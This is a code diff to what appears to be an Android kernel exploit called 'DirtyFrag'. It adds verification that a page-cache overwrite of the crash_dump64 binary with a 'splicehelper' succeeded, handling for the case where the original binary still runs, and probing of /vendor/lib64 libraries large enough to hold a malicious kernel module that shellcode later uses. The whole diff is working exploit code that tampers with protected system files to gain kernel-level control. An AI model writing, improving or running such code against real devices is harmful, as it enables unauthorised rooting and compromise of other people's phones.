@@ -125,7 +125,9 @@ static int read_vendor_content(off_t offset, uint8_t buf[16], struct Reporter *r
         else
             REPORTLN("read_vendor at 0x%lx got %d bytes (status 0x%x)",
                      (long)offset, n, status);
-        return -1;
+        /* Signal 6 is SIGABRT. The helper never raises it; the original
+         * crash_dump64 does, when that is still the program that executed. */
+        return WIFSIGNALED(status) ? -2 : -1;
     }
     return 0;
 }
@@ -260,7 +262,12 @@ static int patch_file_cbc(const char *path, const char *payload, size_t len,
         uint8_t old_content[16] = {0};
 
         if (use_helper) {
-            if (read_vendor_content(off, old_content, reporter) < 0) {
+            int rd = read_vendor_content(off, old_content, reporter);
+            if (rd == -2) {
+                REPORTLN("crash_dump64 aborted; the page-cache patch is not the program that ran");
+                rc = -1; break;
+            }
+            if (rd < 0) {
                 rc = -1; break;
             }
         } else {
@@ -412,6 +419,82 @@ static char *pad16(const char *data, size_t len, size_t *out_len) {
 }
 
 
+static int verify_helper_image(const char *payload, size_t len, struct Reporter *reporter) {
+    uint8_t got[16];
+    int fd;
+    ssize_t n;
+
+    if (len < 32)
+        return -1;
+    fd = open(kCrashDump, O_RDONLY | O_CLOEXEC);
+    if (fd < 0) {
+        REPORTLN("crash_dump64 verify open failed: %s", strerror(errno));
+        return -1;
+    }
+    n = pread(fd, got, 16, 16);
+    close(fd);
+    if (n != 16 || memcmp(got, payload + 16, 16) != 0) {
+        REPORTLN("crash_dump64 verification failed");
+        REPORTLN("page-cache patch did not land; this kernel is not vulnerable to DirtyFrag");
+        return -1;
+    }
+    REPORTLN("crash_dump64 verification ok");
+    return 0;
+}
+
+/* The app often cannot stat /vendor. These are tried, largest carrier first,
+ * only after crash_dump64 has been verified to be the helper. */
+static const char *const kVendorProbe[] = {
+    "/vendor/lib64/libstagefright_aidl_bufferpool2.so",
+    "/vendor/lib64/libbinderdebug.so",
+    "/vendor/lib64/libstagefrighthw.so",
+};
+
+static int set_ko_target(const char *path) {
+    size_t n = strlen(path);
+
+    if (n == 0 || n > 63)
+        return -1;
+    memcpy(libcxx_ko_target, path, n + 1);
+    return 0;
+}
+
+static int probe_vendor_target(size_t ko_len, struct Reporter *reporter) {
+    uint8_t ignore[16];
+    size_t i;
+
+    if (ko_len < 16)
+        return -1;
+
+    for (i = 0; i < sizeof(kVendorProbe) / sizeof(kVendorProbe[0]); i++) {
+        int at_start, at_end;
+
+        if (set_ko_target(kVendorProbe[i]) != 0)
+            continue;
+        REPORTLN("probe %s", kVendorProbe[i]);
+        at_start = read_vendor_content(0, ignore, reporter);
+        if (at_start == -2) {
+            REPORTLN("stopping; crash_dump64 did not run the helper");
+            return -1;
+        }
+        if (at_start != 0)
+            continue;
+        at_end = read_vendor_content((off_t)ko_len - 16, ignore, reporter);
+        if (at_end == -2) {
+            REPORTLN("stopping; crash_dump64 did not run the helper");
+            return -1;
+        }
+        if (at_end != 0) {
+            REPORTLN("%s is too small for the module", kVendorProbe[i]);
+            continue;
+        }
+        REPORTLN("found ko_target: %s", kVendorProbe[i]);
+        return 0;
+    }
+    REPORTLN("no vendor library could hold the module");
+    return -1;
+}
+
 static int patch_ko(struct Reporter *reporter, const char *flavor) {
     /* pick KO image */
     int andr = 0, major = 0, minor = 0;
@@ -436,12 +519,21 @@ static int patch_ko(struct Reporter *reporter, const char *flavor) {
     if (!sh_buf) return -1;
     REPORTLN("* patch #1 (crash_dump64 ← splicehelper, %zu bytes)", sh_len_padded);
     int ret = patch_file_cbc(kCrashDump, sh_buf, sh_len_padded, 0, 0, reporter);
+    if (!ret)
+        ret = verify_helper_image(sh_buf, sh_len_padded, reporter);
     free(sh_buf);
     if (ret) { REPORTLN("patch #1 failed: %d", ret); return ret; }
 
     size_t ko_len_padded;
     char *ko_buf = pad16(ko->start, (size_t)(ko->end - ko->start), &ko_len_padded);
     if (!ko_buf) return -1;
+
+    /* No path from the app means it could not stat /vendor. Probe after the
+     * helper is verified, then keep the chosen path for the shellcode. */
+    if (!libcxx_ko_target[0]) {
+        ret = probe_vendor_target(ko_len_padded, reporter);
+        if (ret) { free(ko_buf); return ret; }
+    }
 
     /* patch #2: write KO into vendor lib via crash_dump bridge */
     REPORTLN("* patch #2 (%s ← dirtyfrag.ko, %zu bytes)", libcxx_ko_target, ko_len_padded);
